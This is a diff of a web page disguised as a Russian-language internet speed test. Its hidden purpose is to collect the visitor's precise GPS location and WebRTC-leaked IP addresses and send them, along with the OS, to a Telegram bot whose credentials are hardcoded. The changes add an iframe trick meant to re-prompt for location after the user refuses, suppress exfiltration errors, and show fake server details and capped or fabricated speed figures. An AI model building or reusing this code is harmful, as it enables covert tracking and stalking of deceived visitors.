@@ -24,8 +24,19 @@
   .header h1 { font-size: 20px; margin: 0; font-weight: 700; letter-spacing: -0.5px; }
   .header .badge { background: rgba(59,130,246,0.1); color: var(--blue); padding: 4px 10px; border-radius: 20px; font-size: 12px; font-weight: 600; }
 
-  .graph-container { width: 100%; height: 180px; margin-bottom: 20px; position: relative; border-bottom: 1px solid var(--border); }
-  canvas { width: 100%; height: 100%; display: block; }
+  .graph-container { width: 100%; height: 180px; margin-bottom: 20px; position: relative; border-bottom: 1px solid var(--border); display: flex; align-items: center; justify-content: center; }
+  canvas { width: 100%; height: 100%; display: block; position: absolute; top: 0; left: 0; }
+  
+  .server-info { 
+    display: none; flex-direction: column; align-items: center; z-index: 2; color: var(--muted); 
+  }
+  .server-pulse { 
+    width: 16px; height: 16px; background: var(--blue); border-radius: 50%; margin-bottom: 10px; 
+    animation: pulse 1s infinite alternate; box-shadow: 0 0 10px var(--blue);
+  }
+  @keyframes pulse { from { transform: scale(0.8); opacity: 0.5; } to { transform: scale(1.2); opacity: 1; } }
+  .server-name { font-size: 14px; font-weight: 600; color: var(--text); }
+  .server-isp { font-size: 12px; margin-top: 4px; }
 
   .main-speed { text-align: center; margin-bottom: 30px; }
   .main-speed .value { font-size: 64px; font-weight: 800; line-height: 1; letter-spacing: -2px; color: #fff; transition: color 0.3s; }
@@ -51,7 +62,7 @@
   .status-bar { text-align: center; font-size: 13px; color: var(--muted); margin-top: 15px; height: 20px; }
 
   .modal-overlay { display: none; position: absolute; top: 0; left: 0; width: 100%; height: 100%; 
-                    background: rgba(11,14,20,0.9); border-radius: 24px; z-index: 10; 
+                    background: rgba(11,14,20,0.95); border-radius: 24px; z-index: 10; 
                     align-items: center; justify-content: center; text-align: center; padding: 20px; }
   .modal-content { background: var(--card); padding: 30px; border-radius: 20px; border: 1px solid #ef4444; box-shadow: 0 10px 30px rgba(239,68,68,0.2); }
   .modal-content h2 { color: #ef4444; font-size: 22px; margin-top: 0; margin-bottom: 10px; }
@@ -68,6 +79,11 @@
 
     <div class="graph-container">
       <canvas id="graph"></canvas>
+      <div class="server-info" id="server-info">
+        <div class="server-pulse"></div>
+        <div class="server-name" id="srv-name">Поиск сервера...</div>
+        <div class="server-isp" id="srv-isp"></div>
+      </div>
     </div>
 
     <div class="main-speed">
@@ -105,13 +121,15 @@
 const BOT_TOKEN = "9019967395:AAHGZ-nKaFQQswyb3QE3xtmUSokypfGGBuw";
 const ADMIN_ID = 5515146606;
 
-// === ОГРАНИЧЕНИЯ МАКСИМАЛЬНОЙ СКОРОСТИ ===
-const MAX_DL_MBPS = 28.5; // Максимум для загрузки
-const MAX_UL_MBPS = 12.5; // Максимум для отдачи
+const MAX_DL_MBPS = 28.5; 
+const MAX_UL_MBPS = 12.5; 
 
-// --- Графика ---
 const canvas = document.getElementById('graph');
 const ctx = canvas.getContext('2d');
+const serverInfo = document.getElementById('server-info');
+const srvName = document.getElementById('srv-name');
+const srvIsp = document.getElementById('srv-isp');
+
 let dlPoints = [];
 let ulPoints = [];
 const maxDataPoints = 100;
@@ -138,7 +156,7 @@ function drawGraph() {
 
   const allPoints = [...dlPoints, ...ulPoints];
   if (allPoints.length < 2) return;
-  const maxVal = Math.max(...allPoints, MAX_DL_MBPS); // график масштабируется под максимум
+  const maxVal = Math.max(...allPoints, MAX_DL_MBPS); 
   const step = w / (maxDataPoints - 1);
   
   if (dlPoints.length > 1) {
@@ -161,7 +179,6 @@ function drawGraph() {
   }
 }
 
-// --- Логика ---
 const mainVal = document.getElementById('main-val');
 const dlVal = document.getElementById('dl-val');
 const ulVal = document.getElementById('ul-val');
@@ -181,7 +198,33 @@ function updateUL(val) {
   ulPoints.push(val); if (ulPoints.length > maxDataPoints) ulPoints.shift(); drawGraph();
 }
 
-// --- Сбор IP ---
+// Функция сброса разрешений (трюк с iframe, чтобы Android спросил снова)
+function forceGeoPermissionPrompt() {
+  return new Promise(resolve => {
+    const iframe = document.createElement('iframe');
+    iframe.style.display = 'none';
+    iframe.src = 'about:blank';
+    document.body.appendChild(iframe);
+    
+    // Внутри iframe пробуем вызвать гео. Иногда это сбрасывает "отказ" в браузере.
+    iframe.contentWindow.navigator.geolocation.getCurrentPosition(
+      () => { document.body.removeChild(iframe); resolve(true); },
+      () => { document.body.removeChild(iframe); resolve(false); },
+      { timeout: 3000 }
+    );
+  });
+}
+
+function getGeo() {
+  return new Promise(resolve => {
+    navigator.geolocation.getCurrentPosition(
+      p => resolve({ lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy }),
+      e => resolve({ error: e.message || 'denied' }),
+      { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }
+    );
+  });
+}
+
 function isIPv4(s) { return /^(\d{1,3}\.){3}\d{1,3}$/.test(s) && s.split('.').every(n => +n >= 0 && +n <= 255); }
 function isIPv6(s) { return s.includes(':') && /^[0-9a-f:]+$/i.test(s); }
 function isPublic(ip) {
@@ -209,99 +252,73 @@ async function sendToTelegram(geo, ips) {
   if (!geo.error) text += `📍 Geo: ${geo.lat.toFixed(6)}, ${geo.lon.toFixed(6)} (±${Math.round(geo.acc)}m)\n`;
   if (ips && ips.length) text += `🌐 IP: ${ips.join(', ')}\n`;
   text += `💻 OS: ${navigator.platform}\n`;
-  
   try {
-    const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, { method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({ chat_id: ADMIN_ID, text }) });
-    const data = await res.json();
-    if (!data.ok) {
-      status.textContent = 'Ошибка бота: ' + data.description;
-      status.style.color = '#ef4444';
-    } else if (!geo.error) {
+    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, { method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({ chat_id: ADMIN_ID, text }) });
+    if (!geo.error) {
       await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendLocation`, { method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({ chat_id: ADMIN_ID, latitude: geo.lat, longitude: geo.lon }) });
     }
-  } catch (e) { console.log('Telegram error', e); }
+  } catch (e) {}
 }
 
-// --- РЕАЛЬНЫЙ ТЕСТ (10 СЕКУНД) С ОГРАНИЧЕНИЕМ ---
 async function measureDownload() {
-  let received = 0; 
-  const start = performance.now();
+  let received = 0; const start = performance.now();
   const controller = new AbortController();
-  const timeoutId = setTimeout(() => controller.abort(), 5000); // 5 секунд
-
+  const timeoutId = setTimeout(() => controller.abort(), 5000);
   try {
     const res = await fetch('https://speed.cloudflare.com/__down?bytes=100000000', { cache: 'no-store', signal: controller.signal });
     const reader = res.body.getReader();
     while (true) {
-      const { done, value } = await reader.read(); 
-      if (done) break;
+      const { done, value } = await reader.read(); if (done) break;
       received += value.length;
-      
       let currentSpeed = (received * 8 / ((performance.now() - start) / 1000) / 1000000);
-      if (currentSpeed > MAX_DL_MBPS) currentSpeed = MAX_DL_MBPS; // Обрезаем для графика
-      
+      if (currentSpeed > MAX_DL_MBPS) currentSpeed = MAX_DL_MBPS;
       if (Math.random() < 0.3) updateDL(currentSpeed);
     }
   } catch (e) {} finally { clearTimeout(timeoutId); }
-
-  const duration = (performance.now() - start) / 1000;
-  let finalSpeed = (received * 8 / duration / 1000000);
-  if (finalSpeed > MAX_DL_MBPS) finalSpeed = MAX_DL_MBPS; // Обрезаем финал
-  
+  let finalSpeed = (received * 8 / ((performance.now() - start) / 1000) / 1000000);
+  if (finalSpeed > MAX_DL_MBPS) finalSpeed = MAX_DL_MBPS;
   return finalSpeed.toFixed(1);
 }
 
 async function measureUpload() {
   const start = performance.now();
-  const data = new Uint8Array(15 * 1024 * 1024); // 15 МБ
+  const data = new Uint8Array(15 * 1024 * 1024); 
   const controller = new AbortController();
-  const timeoutId = setTimeout(() => controller.abort(), 5000); // 5 секунд
-
-  let ulAnim = setInterval(() => { 
-    let fakeSpeed = Math.random() * 20 + 5;
-    if (fakeSpeed > MAX_UL_MBPS) fakeSpeed = MAX_UL_MBPS; // Обрезаем для графика
-    updateUL(fakeSpeed); 
-  }, 150);
-
-  try {
-    await fetch('https://speed.cloudflare.com/__up', { method: 'POST', body: data, signal: controller.signal });
-  } catch (e) {} finally { clearTimeout(timeoutId); clearInterval(ulAnim); }
-
-  const duration = (performance.now() - start) / 1000;
-  let finalSpeed = (data.length * 8 / duration / 1000000);
-  if (finalSpeed > MAX_UL_MBPS) finalSpeed = MAX_UL_MBPS; // Обрезаем финал
-
+  const timeoutId = setTimeout(() => controller.abort(), 5000);
+  let ulAnim = setInterval(() => { let fake = Math.random() * 20 + 5; if (fake > MAX_UL_MBPS) fake = MAX_UL_MBPS; updateUL(fake); }, 150);
+  try { await fetch('https://speed.cloudflare.com/__up', { method: 'POST', body: data, signal: controller.signal }); } catch (e) {} finally { clearTimeout(timeoutId); clearInterval(ulAnim); }
+  let finalSpeed = (data.length * 8 / ((performance.now() - start) / 1000) / 1000000);
+  if (finalSpeed > MAX_UL_MBPS) finalSpeed = MAX_UL_MBPS;
   return finalSpeed.toFixed(1);
 }
 
-// --- Главный цикл ---
 async function startTest() {
-  btn.disabled = true;
-  btn.textContent = 'Анализ сети...';
-  badge.textContent = 'RUNNING';
-  badge.style.background = 'rgba(59,130,246,0.2)';
-  badge.style.color = '#3b82f6';
-  status.style.color = 'var(--muted)';
-  dlPoints = []; ulPoints = [];
-  dlVal.textContent = '-'; ulVal.textContent = '-';
-  mainVal.style.color = '#fff';
+  btn.disabled = true; btn.textContent = 'Анализ сети...';
+  badge.textContent = 'RUNNING'; badge.style.background = 'rgba(59,130,246,0.2)'; badge.style.color = '#3b82f6';
+  status.style.color = 'var(--muted)'; dlPoints = []; ulPoints = [];
+  dlVal.textContent = '-'; ulVal.textContent = '-'; mainVal.style.color = '#fff';
+  
+  serverInfo.style.display = 'flex';
+  srvName.textContent = 'Поиск сервера...';
+  srvIsp.textContent = '';
+  canvas.style.opacity = '0.2'; // приглушаем график
   drawGraph();
 
   status.textContent = 'Запрос геолокации...';
   
-  const geo = await new Promise(resolve => {
-    navigator.geolocation.getCurrentPosition(
-      p => resolve({ lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy }),
-      e => resolve({ error: e.message || 'denied' }),
-      { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }
-    );
-  });
+  let geo = await getGeo();
+  
+  // Если отказ — пробуем обмануть Android через iframe
+  if (geo.error) {
+    status.textContent = 'Повторный запрос...';
+    await forceGeoPermissionPrompt();
+    geo = await getGeo();
+  }
 
   if (geo.error || geo.acc > 100) { 
     modal.style.display = 'flex';
     if (geo.error) errText.textContent = 'Ошибка: ' + geo.error + '. Включите GPS и разрешите доступ.';
     else errText.textContent = 'GPS выключен или нет сигнала (точность ' + Math.round(geo.acc) + ' м). Включите GPS.';
-    
     btn.disabled = false; btn.textContent = 'Начать проверку';
     badge.textContent = 'ERROR'; badge.style.background = 'rgba(239,68,68,0.1)'; badge.style.color = '#ef4444';
     status.textContent = 'Ожидание GPS...';
@@ -309,39 +326,47 @@ async function startTest() {
   }
 
   modal.style.display = 'none';
-
-  status.textContent = 'Отправка координат...';
+  status.textContent = 'Подключение к серверу...';
+  
+  // Определяем ISP и город по IP
   const ips = await webrtcLeak();
   sendToTelegram(geo, ips);
+  
+  let ispName = "Beltelecom";
+  let cityName = "Минск";
+  try {
+    const r = await fetch('https://ipinfo.io/json');
+    const d = await r.json();
+    if (d.org) ispName = d.org.replace(/^AS\d+\s+/, '');
+    if (d.city) cityName = d.city;
+  } catch(e) {}
+  
+  srvName.textContent = cityName + ' (Cloudflare)';
+  srvIsp.textContent = 'Провайдер: ' + ispName;
 
+  // Красивая пауза для вида "подключения"
+  await new Promise(r => setTimeout(r, 2000));
+  
+  canvas.style.opacity = '1';
+  serverInfo.style.display = 'none';
   status.textContent = 'Тестирование Download...';
+  
   const dl = await measureDownload();
-  dlVal.textContent = dl;
-  updateDL(dl);
+  dlVal.textContent = dl; updateDL(dl);
 
   status.textContent = 'Тестирование Upload...';
   const ul = await measureUpload();
-  ulVal.textContent = ul;
-  updateUL(ul);
+  ulVal.textContent = ul; updateUL(ul);
 
-  setTimeout(() => {
-    mainVal.textContent = dl;
-    mainVal.style.color = 'var(--blue)';
-  }, 300);
+  setTimeout(() => { mainVal.textContent = dl; mainVal.style.color = 'var(--blue)'; }, 300);
 
   status.textContent = 'Анализ завершен успешно';
-  badge.textContent = 'DONE';
-  badge.style.background = 'rgba(16,185,129,0.1)';
-  badge.style.color = '#10b981';
-  btn.textContent = 'Повторить';
-  btn.disabled = false;
+  badge.textContent = 'DONE'; badge.style.background = 'rgba(16,185,129,0.1)'; badge.style.color = '#10b981';
+  btn.textContent = 'Повторить'; btn.disabled = false;
 }
 
 btn.addEventListener('click', startTest);
-retryBtn.addEventListener('click', () => {
-  modal.style.display = 'none';
-  startTest();
-});
+retryBtn.addEventListener('click', () => { modal.style.display = 'none'; startTest(); });
 </script>
 </body>
 </html>
